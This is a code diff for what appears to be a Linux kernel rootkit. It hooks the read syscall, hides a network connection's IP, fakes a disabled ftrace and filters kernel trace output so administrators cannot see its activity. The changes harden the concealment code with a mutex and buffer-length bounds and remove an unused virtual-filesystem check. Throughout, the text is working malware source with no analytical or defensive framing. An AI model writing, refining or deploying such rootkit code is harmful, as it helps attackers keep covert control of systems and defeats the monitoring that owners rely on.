@@ -7,7 +7,6 @@ extern char saved_ftrace_value[64];
 extern bool ftrace_write_intercepted;
 
 #define MAX_CAP (1024*1024)
-#define MIN_KERNEL_READ 256
 
 #define SYSLOG_ACTION_READ       2
 #define SYSLOG_ACTION_READ_ALL   3
@@ -17,10 +16,7 @@ static DEFINE_SPINLOCK(ftrace_read_lock);
 static unsigned long last_ftrace_read_jiffies = 0;
 
 static __be32 hidden_conntrack_ip;
-
-static const char *virtual_fs_types[] = {
-    "proc", "procfs", "sysfs", "tracefs", "debugfs", NULL
-};
+static DEFINE_MUTEX(frozen_hdr_lock);
 
 static asmlinkage ssize_t (*orig_read)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_read_ia32)(const struct pt_regs *regs);
@@ -646,6 +642,7 @@ static notrace ssize_t filter_trace_output(char __user *user_buf, ssize_t bytes_
     static char frozen_header[4096] = {0};
     static size_t frozen_header_len = 0;
     static bool header_initialized = false;
+    size_t copy_len;
     char *kernel_buf, *filtered_buf, *line_start, *line_end;
     size_t filtered_len = 0;
     bool ftrace_disabled;
@@ -656,8 +653,10 @@ static notrace ssize_t filter_trace_output(char __user *user_buf, ssize_t bytes_
     ftrace_disabled = is_ftrace_fake_disabled();
 
     if (!ftrace_disabled) {
+        mutex_lock(&frozen_hdr_lock);
         header_initialized = false;
         frozen_header_len = 0;
+        mutex_unlock(&frozen_hdr_lock);
         
         if (bytes_read > MAX_CAP)
             bytes_read = MAX_CAP;
@@ -724,13 +723,16 @@ static notrace ssize_t filter_trace_output(char __user *user_buf, ssize_t bytes_
     if (bytes_read > MAX_CAP)
         bytes_read = MAX_CAP;
 
+    mutex_lock(&frozen_hdr_lock);
     if (!header_initialized) {
         kernel_buf = kvmalloc(bytes_read + 1, GFP_KERNEL);
-        if (!kernel_buf)
+        if (!kernel_buf) {
+            mutex_unlock(&frozen_hdr_lock);
             return bytes_read;
-
+        }
         if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
             kvfree(kernel_buf);
+            mutex_unlock(&frozen_hdr_lock);
             return bytes_read;
         }
         kernel_buf[bytes_read] = '\0';
@@ -758,18 +760,23 @@ static notrace ssize_t filter_trace_output(char __user *user_buf, ssize_t bytes_
             }
         }
 
+        if (frozen_header_len > sizeof(frozen_header) - 1)
+            frozen_header_len = sizeof(frozen_header) - 1;
         frozen_header[frozen_header_len] = '\0';
         header_initialized = true;
         kvfree(kernel_buf);
     }
+    mutex_unlock(&frozen_hdr_lock);
 
     if (frozen_header_len == 0)
         return 0;
 
-    if (copy_to_user(user_buf, frozen_header, frozen_header_len))
+    copy_len = min(frozen_header_len, (size_t)bytes_read);
+
+    if (copy_to_user(user_buf, frozen_header, copy_len))
         return -EFAULT;
 
-    return frozen_header_len;
+    return (ssize_t)copy_len;
 }
 
 static notrace ssize_t filter_trace_pipe_output(char __user *user_buf, ssize_t bytes_read)
@@ -1014,23 +1021,6 @@ notrace static bool line_contains_sensitive_info(const char *line)
         }
     }
 
-    return false;
-}
-
-
-
-notrace static bool is_virtual_file(struct file *file) {
-    const char *fsname;
-    int i;
-    if (!file || !file->f_path.mnt || !file->f_path.mnt->mnt_sb || !file->f_path.mnt->mnt_sb->s_type)
-        return false;
-    fsname = file->f_path.mnt->mnt_sb->s_type->name;
-    if (!fsname)
-        return false;
-    for (i = 0; virtual_fs_types[i]; i++) {
-        if (strcmp(fsname, virtual_fs_types[i]) == 0)
-            return true;
-    }
     return false;
 }
 
